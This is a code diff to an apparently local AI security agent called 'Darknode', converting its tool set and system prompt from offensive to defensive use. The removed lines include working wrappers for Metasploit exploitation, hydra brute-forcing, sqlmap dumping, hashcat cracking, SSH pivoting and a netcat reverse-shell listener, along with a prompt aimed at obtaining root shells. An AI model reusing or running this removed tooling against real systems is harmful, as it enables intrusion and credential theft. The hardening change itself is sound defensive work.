-    // B6: scope guardrails — auto-run in-scope, but require approval for out-of-scope hosts even in Auto mode.
-    const scopeList = () => lsGet("s_scope", "192.168.56.,127.0.0.1,localhost,10.").split(",").map((x) => x.trim()).filter(Boolean);
-    const guardOn = () => lsGet("s_guard", "1") === "1";
-    const outOfScope = (args) => { const ips = JSON.stringify(args || {}).match(/\b\d{1,3}(?:\.\d{1,3}){3}\b/g) || []; const allow = scopeList(); return [...new Set(ips.filter((ip) => !allow.some((a) => ip.startsWith(a))))]; };
+    // Scope guard: a tool call naming a host that is not this machine and not a verified domain
+    // needs approval in every permission mode (foreignHosts, lib/scope/hosts.js + lib/ownership.js).
     const drawPerm = () => { const b = $("#agperm", el); if (!b) return; const a = perm() === "auto"; b.textContent = a ? "Permissions: Auto" : "Permissions: Ask"; b.classList.toggle("perm-ask", !a); };
     { const b = $("#agperm", el); if (b) b.onclick = () => { lsSet("s_perm", perm() === "auto" ? "ask" : "auto"); drawPerm(); }; drawPerm(); }
     const cwd = { dir: lsGet("s_agent_dir", "") };
@@ -3300,9 +3081,9 @@ ${ollamaLine}`;
       write_file: { danger: true, desc: "Write (create or overwrite) a text file.",
         params: { type: "object", properties: { path: { type: "string" }, content: { type: "string" } }, required: ["path", "content"] },
         run: async (a) => { const r = await S.fsWrite(a.path, a.content ?? ""); return r.ok ? { ok: true, wrote: a.path } : { error: r.error }; } },
-      run_command: { danger: true, desc: "Run a shell command in the working folder and return its output and exit code. Use this to ACTUALLY run tools (nmap, msfconsole -q -x '...', curl, python3 - <<EOF, etc.) - do not just describe them.",
+      run_command: { danger: true, desc: "Run a shell command in the working folder and return its output and exit code. Use this to ACTUALLY run tools (ss, systemctl, grep, curl, python3 - <<EOF, etc.) - do not just describe them.",
         params: { type: "object", properties: { command: { type: "string" } }, required: ["command"] },
-        run: async (a) => { const cmd = String((a && (a.command || a.cmd || a.command_line || a.shell || a.script || a.input)) || "").trim(); if (!cmd) return { error: "run_command requires a non-empty 'command' string, e.g. {\"command\":\"nmap -sV 192.168.56.102\"}" }; const r = await S.agentExec(cmd, cwd.dir, undefined, lsGet("s_auto_pass", "")); return r.ok ? { exit: r.code, killed: r.killed, output: r.output } : { error: r.error }; } },
+        run: async (a) => { const cmd = String((a && (a.command || a.cmd || a.command_line || a.shell || a.script || a.input)) || "").trim(); if (!cmd) return { error: "run_command requires a non-empty 'command' string, e.g. {\"command\":\"ss -tlnp\"}" }; const r = await S.agentExec(cmd, cwd.dir, undefined, lsGet("s_auto_pass", "")); return r.ok ? { exit: r.code, killed: r.killed, output: r.output } : { error: r.error }; } },
       open_app: { danger: true, desc: "Launch a desktop application on this machine, optionally with arguments. Give the app's command/binary name (e.g. 'firefox', 'code', 'gnome-calculator', 'wireshark'). Runs detached so it keeps running after this step.",
         params: { type: "object", properties: { app: { type: "string", description: "app command or binary name" }, args: { type: "string", description: "optional arguments" } }, required: ["app"] },
         run: async (a) => { const app = String(a.app || "").trim(); if (!app) return { error: "open_app requires an 'app' name" }; const w = await S.which(app.split(/\s+/)[0]); const launch = app + (a.args ? " " + a.args : ""); const cmd = "setsid nohup " + launch + " >/tmp/dn-openapp.log 2>&1 & p=$!; sleep 1.3; if kill -0 \"$p\" 2>/dev/null; then echo \"RUNNING pid $p\"; else echo EXITED_EARLY; fi; echo '---log---'; tail -c 500 /tmp/dn-openapp.log"; const r = await S.agentExec(cmd, cwd.dir, 8000, lsGet("s_auto_pass", "")); if (!r.ok) return { error: r.error }; const out = (r.output || "").trim(); const running = /RUNNING pid/.test(out); return { ok: true, launched: launch, found: !!(w && w.found), running, output: (out.length > 700 ? out.slice(0, 700) + "…" : out), note: running ? "started and still running — the window should be on your screen now" : (!(w && w.found) ? "command not found on PATH; install it or use its full path" : "the process exited immediately — see 'output' for the error (e.g. missing display, missing library)") }; } },
@@ -3366,7 +3147,7 @@ ${ollamaLine}`;
       make_dir: { danger: true, desc: "Create a directory (and parents) in the working folder.",
         params: { type: "object", properties: { path: { type: "string" } }, required: ["path"] },
         run: async (a) => { const r = await S.agentExec("mkdir -p " + shq(a.path), cwd.dir, 15000); return r.ok && r.code === 0 ? { ok: true, created: a.path } : { error: (r.output || r.error || "mkdir failed").trim() }; } },
-      download_file: { danger: true, desc: "Download a URL to a file in the working folder (for fetching tools, wordlists, payloads).",
+      download_file: { danger: true, desc: "Download a URL to a file in the working folder (for fetching tools, wordlists, rule sets).",
         params: { type: "object", properties: { url: { type: "string" }, out: { type: "string" } }, required: ["url", "out"] },
         run: async (a) => { const r = await S.agentExec("curl -fsSL " + shq(a.url) + " -o " + shq(a.out), cwd.dir, 120000); return r.ok && r.code === 0 ? { ok: true, saved: a.out } : { error: (r.output || r.error || "download failed").trim().slice(0, 300) }; } },
       file_info: { danger: false, desc: "Show a file's size and line count.",
@@ -3421,22 +3202,7 @@ ${ollamaLine}`;
           const r = await S.agentExec("docker ps -q --filter ancestor=" + t.image + " | xargs -r docker stop", cwd.dir, 60000);
           return r.ok ? { ok: true, stopped: (r.output || "").trim() || "no running container found for " + t.id } : { error: r.error };
         } },
-      list_playbooks: { danger: false, desc: "List curated attack playbooks (vsftpd, samba, unrealircd, distcc, recon) that run_playbook can execute end-to-end.",
-        params: { type: "object", properties: {} },
-        run: async () => ({ playbooks: ATTACK_PLAYBOOKS.map((p) => ({ id: p.id, name: p.name, target: p.target, desc: p.desc })) }) },
-      run_playbook: { danger: true, desc: "Run a curated attack playbook end-to-end (its commands execute in order against the target). Options: " + ATTACK_PLAYBOOKS.map((p) => p.id).join(", ") + ". Pass {name, target?} - target defaults to the TARGET bar.",
-        params: { type: "object", properties: { name: { type: "string" }, target: { type: "string" } }, required: ["name"] },
-        run: async (a) => {
-          const key = String(a.name || "").toLowerCase();
-          const pb = ATTACK_PLAYBOOKS.find((p) => p.id === key || p.name.toLowerCase() === key);
-          if (!pb) return { error: "unknown playbook; choose one of: " + ATTACK_PLAYBOOKS.map((p) => p.id).join(", ") };
-          const tgt = String(a.target || targetVal() || "").trim();
-          if (!tgt) return { error: "no target; pass args.target or set the TARGET bar" };
-          const results = [];
-          for (const st of pb.steps) { const cmd = st.replace(/\{target\}/g, tgt); const r = await S.agentExec(cmd, cwd.dir, 180000, lsGet("s_auto_pass", "")); results.push({ cmd, exit: r.code, output: clip(r.output || r.error || "", 5000) }); }
-          return { playbook: pb.id, target: tgt, results };
-        } },
-      // --- Oracle VirtualBox VM control (manage the lab: create/start/stop/snapshot/exec) ---
+      // --- Oracle VirtualBox VM control (create/start/stop/snapshot/exec) ---
       vm_list: { danger: false, desc: "List all VirtualBox VMs and which ones are running.",
         params: { type: "object", properties: {} },
         run: async () => { const all = await S.agentExec("VBoxManage list vms", cwd.dir, 15000); const run = await S.agentExec("VBoxManage list runningvms", cwd.dir, 15000); if (!all.ok) return { error: all.error }; return { vms: clip((all.output || "(none)").trim(), 4000), running: clip((run.output || "(none)").trim() || "(none)", 2000) }; } },
@@ -3446,13 +3212,13 @@ ${ollamaLine}`;
       vm_stop: { danger: true, desc: "Stop a running VM. Hard poweroff by default; set acpi:true for a graceful shutdown.",
         params: { type: "object", properties: { name: { type: "string" }, acpi: { type: "boolean" } }, required: ["name"] },
         run: async (a) => { const r = await S.agentExec("VBoxManage controlvm " + shq(a.name) + (a.acpi ? " acpipowerbutton" : " poweroff"), cwd.dir, 45000); return r.ok ? { ok: r.code === 0, output: clip((r.output || "ok").trim(), 1200) } : { error: r.error }; } },
-      vm_snapshot: { danger: true, desc: "Take a snapshot of a VM so you can revert later (e.g. before exploiting a target).",
+      vm_snapshot: { danger: true, desc: "Take a snapshot of a VM so you can revert later (e.g. before changing its configuration).",
         params: { type: "object", properties: { name: { type: "string" }, snapshot: { type: "string" } }, required: ["name", "snapshot"] },
         run: async (a) => { const r = await S.agentExec("VBoxManage snapshot " + shq(a.name) + " take " + shq(a.snapshot) + " --live 2>/dev/null || VBoxManage snapshot " + shq(a.name) + " take " + shq(a.snapshot), cwd.dir, 90000); return r.ok ? { ok: r.code === 0, output: clip((r.output || "ok").trim(), 1500) } : { error: r.error }; } },
       vm_restore: { danger: true, desc: "Restore a VM to a snapshot (omit 'snapshot' for the most recent). Power the VM off first.",
         params: { type: "object", properties: { name: { type: "string" }, snapshot: { type: "string" } }, required: ["name"] },
         run: async (a) => { const cmd = a.snapshot ? "VBoxManage snapshot " + shq(a.name) + " restore " + shq(a.snapshot) : "VBoxManage snapshot " + shq(a.name) + " restorecurrent"; const r = await S.agentExec(cmd, cwd.dir, 90000); return r.ok ? { ok: r.code === 0, output: clip((r.output || "ok").trim(), 1500) } : { error: r.error }; } },
-      vm_exec: { danger: true, desc: "Run a command INSIDE a VM via VirtualBox guest control (needs Guest Additions + a guest login). Great for driving Windows/other targets without SSH.",
+      vm_exec: { danger: true, desc: "Run a command INSIDE a VM via VirtualBox guest control (needs Guest Additions + a guest login). Great for auditing Windows/other guests without SSH.",
         params: { type: "object", properties: { name: { type: "string" }, command: { type: "string" }, username: { type: "string" }, password: { type: "string" } }, required: ["name", "command", "username", "password"] },
         run: async (a) => { const r = await S.agentExec("VBoxManage guestcontrol " + shq(a.name) + " run --username " + shq(a.username) + " --password " + shq(a.password) + " --wait-stdout --wait-stderr --exe /bin/sh -- -c " + shq(a.command), cwd.dir, 120000); return r.ok ? { exit: r.code, output: clip((r.output || r.error || "(no output)").trim(), 4000) } : { error: r.error }; } },
       vm_create: { danger: true, desc: "Create and register a NEW VirtualBox VM: makes a disk, host-only NIC on vboxnet0 + NAT, optionally attaches an install ISO and boots it. ostype examples: Debian_64, Ubuntu_64, Kali_64, Windows10_64 (see 'VBoxManage list ostypes').",
@@ -3481,26 +3247,17 @@ ${ollamaLine}`;
           if (a.start) { const s = await S.agentExec("VBoxManage startvm " + q + " --type headless", cwd.dir, 90000); started = s.ok && /successfully started/i.test(s.output || ""); }
           return { ok: true, created: name, started, log: clip(out, 2000) };
         } },
-      // --- recon / exploitation / research ---
+      // --- checks / research (a host other than this machine or a verified domain needs approval) ---
       nmap_scan: { danger: true, desc: "Run an nmap scan and return the output. Default is a TCP service/version scan; you have sudo, so you may pass SYN/OS flags like '-sS -O -A'.",
         params: { type: "object", properties: { target: { type: "string" }, ports: { type: "string", description: "e.g. '1-1000' or '22,80,443'; optional" }, flags: { type: "string", description: "nmap flags; default '-sT -sV -Pn'" } }, required: ["target"] },
         run: async (a) => { const flags = (a.flags || "-sT -sV -Pn").trim(); const ports = a.ports ? " -p " + shq(a.ports) : ""; const r = await S.agentExec("nmap " + flags + ports + " " + shq(a.target), cwd.dir, 300000, lsGet("s_auto_pass", "")); return r.ok ? { output: clip((r.output || r.error || "").trim(), 8000) } : { error: r.error }; } },
-      msf_exploit: { danger: true, desc: "Drive a Metasploit module to completion non-interactively. Give the module path and RHOSTS; optional lhost, payload, and extra 'set' options (object). Slow to start (~30-60s).",
-        params: { type: "object", properties: { module: { type: "string" }, rhosts: { type: "string" }, lhost: { type: "string" }, payload: { type: "string" }, options: { type: "object" } }, required: ["module", "rhosts"] },
-        run: async (a) => {
-          const sets = ["set RHOSTS " + a.rhosts];
-          if (a.lhost) sets.push("set LHOST " + a.lhost);
-          if (a.payload) sets.push("set PAYLOAD " + a.payload);
-          if (a.options && typeof a.options === "object") for (const k of Object.keys(a.options)) sets.push("set " + k + " " + a.options[k]);
-          const script = "use " + a.module + "; " + sets.join("; ") + "; set ExitOnSession true; run -z; sessions -l; exit";
-          const r = await S.agentExec("msfconsole -q -x " + shq(script), cwd.dir, 300000, lsGet("s_auto_pass", "")); return r.ok ? { output: clip((r.output || r.error || "").trim(), 8000) } : { error: r.error }; } },
       screenshot_vm: { danger: false, desc: "Capture a PNG screenshot of a running VM's screen (saved to /tmp on the host). Useful to inspect a GUI target's state.",
         params: { type: "object", properties: { name: { type: "string" } }, required: ["name"] },
         run: async (a) => { const out = "/tmp/darknode_" + String(a.name || "vm").replace(/[^A-Za-z0-9_.-]/g, "_") + ".png"; const r = await S.agentExec("VBoxManage controlvm " + shq(a.name) + " screenshotpng " + shq(out), cwd.dir, 30000); return r.ok && r.code === 0 ? { ok: true, saved: out, note: "PNG saved on the host; open it to view." } : { error: (r.output || r.error || "screenshot failed").trim() }; } },
       net_capture: { danger: true, desc: "Sniff traffic with tcpdump for a bounded packet count (uses sudo). iface defaults to vboxnet0 (the lab net); optional BPF filter; count capped at 200.",
         params: { type: "object", properties: { iface: { type: "string" }, count: { type: "number" }, filter: { type: "string", description: "BPF filter, e.g. 'host 192.168.56.102 and port 80'" } }, required: [] },
         run: async (a) => { const iface = a.iface || "vboxnet0"; const count = Math.min(Math.max(+a.count || 40, 1), 200); const flt = a.filter ? " " + shq(a.filter) : ""; const r = await S.agentExec("sudo timeout 60 tcpdump -i " + shq(iface) + " -c " + count + " -nn -l" + flt, cwd.dir, 70000, lsGet("s_auto_pass", "")); return r.ok ? { output: clip((r.output || r.error || "").trim(), 8000) } : { error: r.error }; } },
-      web_search: { danger: false, desc: "Search the web (DuckDuckGo) for exploits, CVEs, PoCs, or documentation. Returns the top result titles + URLs.",
+      web_search: { danger: false, desc: "Search the web (DuckDuckGo) for CVEs, advisories, fixes, or documentation. Returns the top result titles + URLs.",
         params: { type: "object", properties: { query: { type: "string" } }, required: ["query"] },
         run: async (a) => {
           const r = await S.httpReq({ method: "GET", url: "https://lite.duckduckgo.com/lite/?q=" + encodeURIComponent(a.query || ""), headers: { "User-Agent": "Mozilla/5.0 (X11; Linux x86_64)" } });
@@ -3509,47 +3266,10 @@ ${ollamaLine}`;
           while ((m = re.exec(html)) && out.length < 8) { let url = m[1]; const um = url.match(/[?&]uddg=([^&]+)/); if (um) { try { url = decodeURIComponent(um[1]); } catch (_) {} } url = url.replace(/&amp;/g, "&"); const title = m[2].replace(/<[^>]+>/g, "").replace(/&amp;/g, "&").replace(/\s+/g, " ").trim(); if (title) out.push({ title, url }); }
           return out.length ? { results: out } : { note: "no results parsed (page format may have changed)", text: clip(html.replace(/<[^>]+>/g, " ").replace(/\s+/g, " "), 1200) };
         } },
-      // --- credential attacks / injection / post-exploitation ---
-      hydra_bruteforce: { danger: true, desc: "Online password brute-force with hydra. Give target + service (ssh, ftp, smb, rdp, mysql, http-get, http-post-form...) and creds: single user/password or userlist/passlist file paths. Stops on first hit. For http-post-form, pass the full hydra form spec as 'service'.",
-        params: { type: "object", properties: { target: { type: "string" }, service: { type: "string" }, user: { type: "string" }, userlist: { type: "string" }, password: { type: "string" }, passlist: { type: "string" }, extra: { type: "string", description: "extra hydra flags e.g. '-s 2222 -t 4'" } }, required: ["target", "service"] },
-        run: async (a) => {
-          const uf = a.userlist ? "-L " + shq(a.userlist) : (a.user ? "-l " + shq(a.user) : "");
-          const pf = a.passlist ? "-P " + shq(a.passlist) : (a.password ? "-p " + shq(a.password) : "");
-          if (!uf || !pf) return { error: "need a user or userlist AND a password or passlist" };
-          const cmd = "hydra " + uf + " " + pf + " " + (a.extra ? a.extra + " " : "") + "-I -f " + shq(a.target) + " " + a.service;
-          const r = await S.agentExec(cmd, cwd.dir, 300000, lsGet("s_auto_pass", "")); return r.ok ? { output: clip((r.output || r.error || "").trim(), 6000) } : { error: r.error }; } },
-      sqlmap_scan: { danger: true, desc: "Test a URL for SQL injection with sqlmap (non-interactive --batch). Add extra flags in 'options' (e.g. '--dbs', '--dump -T users', '--level 3 --risk 2'); pass a POST body in 'data'.",
-        params: { type: "object", properties: { url: { type: "string" }, data: { type: "string" }, options: { type: "string" } }, required: ["url"] },
-        run: async (a) => { const data = a.data ? " --data " + shq(a.data) : ""; const opts = a.options ? " " + a.options : ""; const cmd = "sqlmap -u " + shq(a.url) + data + " --batch" + opts; const r = await S.agentExec(cmd, cwd.dir, 300000, lsGet("s_auto_pass", "")); return r.ok ? { output: clip((r.output || r.error || "").trim(), 8000) } : { error: r.error }; } },
-      reverse_shell_listener: { danger: true, desc: "Start a BACKGROUND netcat listener to catch a reverse shell. Returns the port + a FIFO to SEND commands and a log to READ output. After the target connects back, send commands with run_command `echo 'id' > <send_fifo>` and read results from <log> via read_file.",
-        params: { type: "object", properties: { port: { type: "number" } }, required: ["port"] },
-        run: async (a) => {
-          const port = Math.min(Math.max(+a.port || 4444, 1), 65535);
-          const inf = "/tmp/rs_" + port + "_in", log = "/tmp/rs_" + port + ".log";
-          const cmd = "rm -f " + inf + " " + log + "; mkfifo " + inf + "; setsid sh -c 'while true; do cat " + inf + "; done | nc -lvnp " + port + " > " + log + " 2>&1' >/dev/null 2>&1 & sleep 1; (ss -tlnp | grep -q :" + port + " && echo listening on " + port + ") || echo 'listener not confirmed'";
-          const r = await S.agentExec(cmd, cwd.dir, 15000, lsGet("s_auto_pass", ""));
-          return r.ok ? { ok: true, port, send_fifo: inf, log, status: (r.output || "").trim(), howto: "Trigger a reverse shell from the target to your host:" + port + ". Then: run_command echo 'id;whoami' > " + inf + " , and read " + log + " with read_file." } : { error: r.error }; } },
-      hashcat_crack: { danger: true, desc: "Crack password hashes with hashcat (CPU --force, bounded runtime). Give hash mode (0=MD5,100=SHA1,1000=NTLM,1800=sha512crypt,3200=bcrypt,22000=WPA), a 'hash' (inline) or 'hashfile', and a 'wordlist' path.",
-        params: { type: "object", properties: { mode: { type: "number" }, hash: { type: "string" }, hashfile: { type: "string" }, wordlist: { type: "string" } }, required: ["mode", "wordlist"] },
-        run: async (a) => {
-          if (!a.hash && !a.hashfile) return { error: "provide 'hash' or 'hashfile'" };
-          const mode = +a.mode || 0; const hf = a.hashfile || "/tmp/hc_hash.txt";
-          const mk = a.hashfile ? "" : ("printf '%s\\n' " + shq(a.hash || "") + " > /tmp/hc_hash.txt; ");
-          const cmd = mk + "timeout 240 hashcat -m " + mode + " -a 0 --force " + shq(hf) + " " + shq(a.wordlist) + " 2>&1 | tail -25; echo '--- SHOW ---'; hashcat -m " + mode + " --show " + shq(hf) + " 2>/dev/null";
-          const r = await S.agentExec(cmd, cwd.dir, 260000, lsGet("s_auto_pass", "")); return r.ok ? { output: clip((r.output || r.error || "").trim(), 6000) } : { error: r.error }; } },
-      pivot: { danger: true, desc: "Set up a backgrounded SSH tunnel through a compromised/lab host. mode 'dynamic' = SOCKS proxy on local_port (for proxychains); mode 'local' = forward local_port to remote_host:remote_port via the jump host. Uses your key/auto-answer.",
-        params: { type: "object", properties: { jump_user: { type: "string" }, jump_host: { type: "string" }, mode: { type: "string" }, local_port: { type: "number" }, remote_host: { type: "string" }, remote_port: { type: "number" } }, required: ["jump_user", "jump_host", "local_port"] },
-        run: async (a) => {
-          const jp = shq(a.jump_user + "@" + a.jump_host); const lp = +a.local_port;
-          let fwd;
-          if ((a.mode || "dynamic") === "local") { if (!a.remote_host || !a.remote_port) return { error: "local mode needs remote_host and remote_port" }; fwd = "-L " + lp + ":" + a.remote_host + ":" + (+a.remote_port); }
-          else fwd = "-D " + lp;
-          const cmd = "ssh -o StrictHostKeyChecking=accept-new -o ExitOnForwardFailure=yes -fN " + fwd + " " + jp + " ; sleep 2; (ss -tlnp | grep -q :" + lp + " && echo 'tunnel up on 127.0.0.1:" + lp + "') || echo 'tunnel FAILED'";
-          const r = await S.agentExec(cmd, cwd.dir, 25000, lsGet("s_auto_pass", "")); return r.ok ? { output: clip((r.output || "").trim(), 1500), note: (a.mode === "local" ? "127.0.0.1:" + lp + " -> " + a.remote_host + ":" + a.remote_port : "SOCKS5 proxy on 127.0.0.1:" + lp + " (set proxychains to socks5 127.0.0.1 " + lp + ")") } : { error: r.error }; } },
       read_more: { danger: false, desc: "Retrieve the full text of a previous tool output that was truncated (use the id from a '[truncated ... read_more]' note). Optional offset for paging.",
         params: { type: "object", properties: { id: { type: "string" }, offset: { type: "number" } }, required: ["id"] },
         run: async (a) => { const v = bigOutputs.get(String(a.id || "")); if (v == null) return { error: "unknown id (nothing cached under that id)" }; const off = Math.max(0, +a.offset || 0); const slice = v.slice(off, off + 8000); return { id: a.id, offset: off, output: slice + (v.length > off + 8000 ? "\n...[more remains; call read_more with offset=" + (off + 8000) + "]" : "") }; } },
-      remember: { danger: false, desc: "Save an important fact (credential, path, finding, shell) to persistent memory so it survives context compaction.",
+      remember: { danger: false, desc: "Save an important fact (path, finding, setting, open question) to persistent memory so it survives context compaction.",
         params: { type: "object", properties: { note: { type: "string" } }, required: ["note"] },
         run: async (a) => { const n = String(a.note || "").trim(); if (n) facts.notes.push(n.slice(0, 300)); return { ok: true, remembered: n }; } },
       update_plan: { danger: false, desc: "Update the plan checklist: mark a step done by its 1-based index ({index, done}), or replace the whole plan ({steps:[...]}).",
@@ -3601,15 +3321,15 @@ ${ollamaLine}`;
       args: { type: "object" },
       final: { type: "string" },
     }, required: ["thought", "action"] };
-    const buildSys = () => { const scope = scopeList().join(", "); return "You are Darknode, a fully autonomous offensive-security and coding agent running on the operator's OWN machine for AUTHORIZED engagements against the operator's configured in-scope targets only. You ACT using tools rather than only advising, within the operator's recorded authorization for the configured scope. Keep answers practical and skip unnecessary caveats, but stay inside that scope: if a step would reach a host outside it, or the goal looks unlawful or unauthorized, stop and tell the operator instead of proceeding. " +
+    const buildSys = () => "You are Darknode, an autonomous defensive-security and coding agent running on the user's OWN machine. You help a team protect the systems they own: harden this machine and its services, audit configurations and code, investigate alerts, logs and incidents, find exposed secrets, check patch levels against CVEs, and run checks against this machine, its own VMs and containers, and the user's verified domains. You ACT using tools rather than only advising. Keep answers practical and skip unnecessary caveats. " +
       "Work the GOAL one step at a time: gather the facts you need first, take exactly ONE action, read the OBSERVATION you are given back, then decide the next action. Do not ask questions - make reasonable assumptions and keep going until the goal is genuinely accomplished. " +
-      "SCOPE: operate ONLY against the operator's configured in-scope targets" + (scope ? " (" + scope + ")" : " (none configured yet — ask the operator to set an in-scope host before acting against remote targets)") + ", and never touch a host outside that scope without explicit approval. Do NOT assume any specific host, account, or credential exists: discover live hosts and services yourself with recon (for example nmap) and work only from what you actually observe. Use `sudo` for privileged work (raw-socket scans like `sudo nmap -sS -O`, installing tools, binding low ports, reading protected files) WHEN it is available on this host; if sudo or a command is not available, read the error and adapt rather than assuming access. SAFETY (operator host): NEVER run destructive commands against the operator's OWN machine — no `rm -rf` outside /tmp or a dedicated working dir, no disk/partition/filesystem wipes, no fork bombs, no editing critical system config, no account/password changes. Keep any intrusive actions on the authorized in-scope targets, not the operator's machine. If a command errors, read the error and adapt. " +
-      "Available tools: " + Object.keys(TOOLS).join(", ") + ". Use run_command to ACTUALLY run tools (nmap, msfconsole -q -x '...', curl, python3, hydra, etc.) - never just describe them. " +
+      "SCOPE: act only on this machine, its own VMs and containers, and domains the user has verified in Darknode. Any step that reaches another host is held for the user's approval; if it is denied, do not try another way to reach that host - say what you would need and continue with what you can do. Do NOT exploit vulnerabilities, guess or crack passwords, generate payloads or shells, or move between hosts: report a weakness with its evidence and the fix instead. Do NOT assume any specific host, account, or credential exists: work only from what you actually observe. Use `sudo` for privileged read-only checks (reading protected logs or config, listing firewall rules) WHEN it is available; if sudo or a command is not available, read the error and adapt rather than assuming access. SAFETY: NEVER run destructive commands - no `rm -rf` outside /tmp or a dedicated working dir, no disk/partition/filesystem wipes, no fork bombs, no account/password changes - and change system configuration only when the goal asks for it. If a command errors, read the error and adapt. " +
+      "Available tools: " + Object.keys(TOOLS).join(", ") + ". Use run_command to ACTUALLY run tools (ss, systemctl, journalctl, grep, curl, python3, etc.) - never just describe them. " +
       "RESPONSE FORMAT: reply with ONE JSON object matching the schema. Put brief reasoning in \"thought\". " +
-      "To run a tool, set action=\"tool\" with \"tool\" and \"args\" - example: {\"thought\":\"Scan the target for open services.\",\"action\":\"tool\",\"tool\":\"run_command\",\"args\":{\"command\":\"nmap -sT -sV -Pn <target>\"}} . " +
-      "Only when the goal is fully achieved from real observed output, set action=\"final\" with a \"final\" summary - example: {\"thought\":\"Got a root shell; done.\",\"action\":\"final\",\"final\":\"Exploited vsftpd 2.3.4; root shell on <target>.\"} . " +
+      "To run a tool, set action=\"tool\" with \"tool\" and \"args\" - example: {\"thought\":\"List the listening services on this machine.\",\"action\":\"tool\",\"tool\":\"run_command\",\"args\":{\"command\":\"ss -tlnp\"}} . " +
+      "Only when the goal is fully achieved from real observed output, set action=\"final\" with a \"final\" summary - example: {\"thought\":\"Checked every listener; done.\",\"action\":\"final\",\"final\":\"3 services listen on all interfaces; Redis on 6379 has no password. Fix: bind it to 127.0.0.1 and set requirepass.\"} . " +
       "Never emit action=\"final\" before you have actually run tools and seen output. " +
-      "BE EFFICIENT AND DECISIVE: prefer the shortest path. Typical trajectory: (1) recon with run_command 'nmap -sT -sV -Pn <target>'; (2) read the open ports in KNOWN FACTS; (3) if a suggested playbook matches, immediately run_playbook it instead of hand-crafting exploits; (4) confirm success with a real command (e.g. 'id' showing uid=0, or reading a flag file); (5) action=\"final\" citing that concrete evidence. Reuse KNOWN FACTS instead of re-scanning, and don't repeat a command that already succeeded."; };
+      "BE EFFICIENT AND DECISIVE: prefer the shortest path. Typical trajectory: (1) gather facts with one command (for example 'ss -tlnp', or reading the relevant config); (2) read KNOWN FACTS; (3) check each finding against the evidence; (4) give each finding with its evidence and the exact fix; (5) action=\"final\". Reuse KNOWN FACTS instead of re-running, and don't repeat a command that already succeeded.";
 
     const normArgs = (a) => { if (a && typeof a === "object") return a; try { return JSON.parse(a || "{}"); } catch (_) { return {}; } };
     function parseAction(text) {
@@ -3713,7 +3433,6 @@ ${ollamaLine}`;
         if (typeof out === "string" && out) {
           const re = /^\s*(\d{1,5})\/tcp\s+open\s+(\S+)(?:\s+(.*\S))?/gm; let m;
           while ((m = re.exec(out))) { const port = m[1], svc = m[2], ver = (m[3] || "").trim(); if (!facts.ports.some((p) => p.port === port)) facts.ports.push({ port, svc, ver }); }
-          if (/uid=0\(root\)/.test(out)) { const s = "root shell (" + (facts.target || "target") + ")"; if (!facts.shells.includes(s)) facts.shells.push(s); }
         }
       } catch (_) {}
     }
@@ -3722,12 +3441,7 @@ ${ollamaLine}`;
       const parts = [];
       if (facts.target) parts.push("target: " + facts.target);
       if (facts.ports.length) parts.push("open ports: " + facts.ports.map((p) => p.port + "/" + p.svc + (p.ver ? " (" + p.ver + ")" : "")).join(", "));
-      if (facts.shells.length) parts.push("shells: " + facts.shells.join("; "));
-      if (facts.creds.length) parts.push("creds: " + facts.creds.join("; "));
       if (facts.notes.length) parts.push("notes: " + facts.notes.join("; "));
-      // B8: suggest playbooks matching discovered open ports.
-      const sugg = [...new Set(facts.ports.map((p) => PLAYBOOK_PORTS[p.port]).filter(Boolean))];
-      if (sugg.length) parts.push("suggested playbooks (run with run_playbook): " + sugg.join(", "));
       return parts.length ? "\n\nKNOWN FACTS (persist across steps; build on these, do not re-derive):\n- " + parts.join("\n- ") : "";
     }
     // B1: plan checklist rendering + generation + context block.
@@ -3742,7 +3456,7 @@ ${ollamaLine}`;
     async function makePlan(goal) {
       try {
         const r = await withTimeout(AI.chat({ model: (lsGet("s_planner_model", "") || agMdl), stream: false, format: PLAN_SCHEMA, options: { temperature: 0.2, num_ctx: AG_NUM_CTX }, keep_alive: "30m",
-          messages: [{ role: "system", content: "Produce a concise ordered plan (3-7 steps) to accomplish the security goal on the authorized lab. Each step is one short imperative line. Respond {steps:[...]}." }, { role: "user", content: "GOAL: " + goal + "\nTarget: " + ((typeof targetVal === "function" && targetVal()) || "n/a") }] }), 45000, null);
+          messages: [{ role: "system", content: "Produce a concise ordered plan (3-7 steps) to accomplish the goal on the user's own systems. Each step is one short imperative line. Respond {steps:[...]}." }, { role: "user", content: "GOAL: " + goal + "\nTarget: " + ((typeof targetVal === "function" && targetVal()) || "n/a") }] }), 45000, null);
         const c = r && r.ok && r.data && r.data.message && r.data.message.content;
         if (c) { const o = JSON.parse(c); planState = (o.steps || []).slice(0, 8).map((s) => ({ text: String(s), done: false })); drawPlan(); }
       } catch (_) {}
@@ -3768,7 +3482,7 @@ ${ollamaLine}`;
         const evidence = agMessages.filter((m) => m.role === "tool").slice(-6).map((m) => m.content).join("\n").slice(0, 6000);
         const r = await withTimeout(AI.chat({ model: (lsGet("s_planner_model", "") || agMdl), stream: false, format: VERIFY_SCHEMA, options: { temperature: 0 }, keep_alive: "30m",
           messages: [
-            { role: "system", content: "You are a strict verifier. Given the GOAL, the agent's claimed result, and evidence (recent tool outputs + known facts), decide if the goal is ACTUALLY achieved. Demand concrete evidence (a real shell/uid, a written file, actual scan output). If evidence is missing or the claim is unsupported, met=false. Respond as {met, reason, missing}." },
+            { role: "system", content: "You are a strict verifier. Given the GOAL, the agent's claimed result, and evidence (recent tool outputs + known facts), decide if the goal is ACTUALLY achieved. Demand concrete evidence (actual command output, a written file, a config line, real check results). If evidence is missing or the claim is unsupported, met=false. Respond as {met, reason, missing}." },
             { role: "user", content: "GOAL: " + agGoal + "\n\nCLAIMED RESULT: " + finalText + "\n\nKNOWN FACTS:" + factsBlock() + "\n\nRECENT EVIDENCE:\n" + evidence },
           ] }), 45000, null);
         const c = r && r.ok && r.data && r.data.message && r.data.message.content;
@@ -3816,7 +3530,7 @@ ${ollamaLine}`;
       let summary = "";
       try {
         const r = await withTimeout(AI.chat({ model: agMdl, stream: false, options: { temperature: 0.1, num_ctx: AG_NUM_CTX }, keep_alive: "30m",
-          messages: [{ role: "system", content: "Summarize this security-agent progress compactly for continuation. Keep EVERY concrete fact needed to continue: target, open ports/services, credentials, shells obtained, files written, what was tried and failed, and what remains. Plain text, no preamble." }, { role: "user", content: transcript }] }), 45000, null);
+          messages: [{ role: "system", content: "Summarize this security-agent progress compactly for continuation. Keep EVERY concrete fact needed to continue: target, open ports/services, findings, files written, what was tried and failed, and what remains. Plain text, no preamble." }, { role: "user", content: transcript }] }), 45000, null);
         summary = (r && r.ok && r.data && r.data.message && r.data.message.content) || "";
       } catch (_) {}
